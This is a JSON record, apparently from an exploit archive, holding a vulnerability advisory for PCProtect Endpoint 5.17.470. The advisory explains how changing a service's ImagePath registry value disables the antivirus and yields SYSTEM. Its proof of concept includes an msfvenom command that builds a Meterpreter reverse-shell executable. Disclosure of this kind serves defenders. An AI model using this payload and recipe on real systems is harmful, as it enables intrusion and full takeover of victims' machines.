@@ -1,0 +1,13 @@
+{
+    "id": 37856,
+    "title": "PCProtect Endpoint 5.17.470 Tampering / Privilege Escalation Vulnerability",
+    "author": "Yehia Elghaly",
+    "date": "07/26/2022",
+    "date_parsed": 1658793600,
+    "cves": [],
+    "cve_id": null,
+    "category": "local-exploits",
+    "platform": null,
+    "source": "0day.today",
+    "content": "id: 37856\ndate: 07/26/2022\ntitle: PCProtect Endpoint 5.17.470 Tampering / Privilege Escalation Vulnerability\nauthor: Yehia Elghaly\ncves: \n\n[+] Credits: Yehia Elghaly (aka Mrvar0x)    \n[+] Website: https://mrvar0x.com/\n[+] Source:  https://mrvar0x.com/2022/07/21/pcprotect-endpoint-tampering-exploit/\n\nVendor:\n=============\nwww.pcprotect.com\n\n\nProduct:\n===========\nPCProtect Endpoint Protection v5.17.470\n\nPCProtect is a malware detection and antivirus scanner. It uses advanced heuristics and a massive, continuously updated database to detect malware files on Windows, macOS, and Android devices. It also has an iOS app.\nPCProtect also includes additional features, including:\nWeb shield - Virtual private network (VPN) - Data breach monitor - Identity theft protection - System optimizer- Password manager- And much more\u2026\n\n\nVulnerability Type:\n===================\nMissing Tamper Protection\nIncorrect Authorization\n\nCVE Reference:\n==============\nN/A\n\n\nSecurity Issue:\n================\nPCProtect Antivirus prior to version 5.17.470 installed on Microsoft Windows does not provide sufficient anti-tampering protection of services by users with Administrator privileges. This could result in a user disabling PCProtect Antivirus and the protection offered by it. Also It lead to Raised privilege to SYSTEM.\n\nThat can occurred by modifying a specific registry key.\nComputer\\HKEY_LOCAL_MACHINE\\SYSTEM\\CurrentControlSet\\Services\\SecurityService\nChange ImagePath path to a malicious executable.\n\n\nExploit/POC:\n=============\nCreate malicious executable through msfvenom\n\nmsfvenom -p windows/meterpreter/reverse_tcp LHOST=$LOCALIP LPORT=4444 -f exe -o meta.exe\n\nModify (ImagePath) with the path of the malicious executable - Restart\n\n\nNetwork Access:\n===============\nLocal\n\n\nSeverity:\n=========\nHigh\n\n\n[+] Disclaimer\nThe author is not responsible for any misuse of the information contained herein and accepts no responsibility\nfor any damage caused by the use or misuse of this information. The author prohibits any malicious use of security related information\nor exploits by the author or elsewhere. All content (c).\n\nMrvar0x\n\n#  0day.today [2023-03-25]  #"
+}
